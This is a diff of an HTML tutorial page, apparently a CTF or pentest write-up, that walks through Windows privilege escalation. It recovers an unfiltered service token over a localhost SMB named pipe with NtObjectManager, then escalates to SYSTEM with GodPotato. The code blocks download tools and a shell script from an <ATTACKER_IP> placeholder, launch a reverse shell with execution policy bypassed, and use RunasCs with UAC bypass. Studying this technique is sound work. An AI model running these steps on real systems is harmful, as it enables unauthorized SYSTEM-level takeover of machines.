@@ -864,13 +864,7 @@ whoami /priv             <span class="c"> # <bdi dir="ltr">SeImpersonatePrivileg
 </tr>
 </tbody></table></div>
 <p class="k k-note"><strong>Why it works:</strong> When the service starts, Windows creates a logon session for the account, and <strong>LSASS</strong> keeps the first token made in it. That is the original token, before the filtering. When you open a named pipe through <code>\\localhost\pipe\...</code>, the connection goes over <strong>SMB</strong>, and the SMB client runs in the kernel and authenticates with the token saved for the session, not with your process&#39;s token. So when your pipe impersonates the client, you get the original token.</p>
-<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
-    A[Shell as svc_sql&lt;br/&gt;filtered token] --&gt; B[Create a named pipe and wait]
-    B --&gt; C[&quot;Open it from localhost over SMB&quot;]
-    C --&gt; D[The kernel uses the original token&lt;br/&gt;saved in LSASS]
-    D --&gt; E[Impersonate the client&lt;br/&gt;= a token with SeImpersonate]
-    E --&gt; F[Run GodPotato with that token]
-    F --&gt; S[NT AUTHORITY\SYSTEM]</pre></figure>
+<figure><img src="../images/diag-lpe-pipe-flow-en.png" alt="The scenario step by step" width="1600" height="1909" loading="lazy" decoding="async"><figcaption>The whole flow: the first 3 steps use the filtered token, and from step 4 you hold the original token, which has SeImpersonate</figcaption></figure>
 <h5>1) Prepare the module on your machine and copy it over</h5>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">on your machine, in pwsh</bdi></span>
 Save-Module -Name NtObjectManager -Path .
@@ -881,6 +875,7 @@ iwr http://&lt;ATTACKER_IP&gt;/NtObjectManager.zip -OutFile NtObjectManager.zip
 Expand-Archive NtObjectManager.zip -DestinationPath .
 cd .\&lt;VERSION&gt;           <span class="c"> # <bdi dir="ltr">a folder named after the version, 2.0.1 for example</bdi></span>
 Import-Module .\NtObjectManager.psm1</code></pre></div>
+<p class="k k-tip"><strong>If the PowerShell Gallery is not available:</strong> build the module yourself from the repo in Visual Studio, with the <strong>Release</strong> configuration.</p>
 <h5>2) Get the original token</h5>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>$pipe = New-NtNamedPipeFile \\.\pipe\&lt;PIPE_NAME&gt; -Win32Path
 $job = Start-Job { $pipe.Listen() }
@@ -892,6 +887,7 @@ $token = Use-NtObject($pipe.Impersonate()) { Get-NtToken -Impersonation }
 <span class="c"># <bdi dir="ltr">make sure SeImpersonatePrivilege is there</bdi></span>
 $token.Privileges | ft Name, Attributes, DisplayName</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>New-NtNamedPipeFile</code> creates the pipe, <code>Start-Job</code> makes it wait in the background so your shell does not hang, and <code>Get-NtFile</code> is the client that connects. <code>Impersonate()</code> impersonates the client, and <code>Get-NtToken -Impersonation</code> takes a copy of the token. If you connect with <code>\\.\pipe\</code> instead of <code>\\localhost\pipe\</code>, the connection does not go over SMB and you do not get the original token.</p>
+<figure><img src="../images/diag-lpe-pipe-tokens.png" alt="The token before and after the named pipe" width="2560" height="787" loading="lazy" decoding="async"><figcaption>The same account with a different token: the shell has no SeImpersonate, and the token that comes back from the pipe does (an illustration, with output shortened from the 0xdf post)</figcaption></figure>
 <h5>3) Test the token, then go to SYSTEM</h5>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">the output does not show in your shell, so write it to a file</bdi></span>
 New-Win32Process -CommandLine 'cmd.exe /c whoami /priv &gt; C:\ProgramData\out.txt 2&gt;&amp;1' -Token $token
@@ -902,6 +898,7 @@ iwr http://&lt;ATTACKER_IP&gt;/GodPotato-NET4.exe -OutFile C:\ProgramData\gp.exe
 iwr http://&lt;ATTACKER_IP&gt;/shell.ps1 -OutFile C:\ProgramData\shell.ps1
 New-Win32Process -CommandLine 'C:\ProgramData\gp.exe -cmd &quot;powershell -ep bypass -File C:\ProgramData\shell.ps1&quot;' -Token $token</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> <code>New-Win32Process -Token</code> starts a new process with the original token, while your first shell stays filtered. That is why GodPotato has to be started from here with <code>-Token</code>, not directly from the shell. The reverse shell reaches you as <code>nt authority\system</code>.</p>
+<figure><img src="../images/diag-lpe-pipe-system.png" alt="From the token to SYSTEM" width="2560" height="661" loading="lazy" decoding="async"><figcaption>GodPotato runs with the recovered token, and the reverse shell arrives as SYSTEM (an illustration, with output shortened from the 0xdf post)</figcaption></figure>
 <h5>Alternative: if you know the account&#39;s password</h5>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>.\RunasCs.exe &lt;USER&gt; &lt;PASSWORD&gt; &quot;whoami /priv&quot; --logon-type 5 --bypass-uac
 .\RunasCs.exe &lt;USER&gt; &lt;PASSWORD&gt; cmd.exe -r &lt;IP&gt;:&lt;PORT&gt; --logon-type 5 --bypass-uac</code></pre></div>
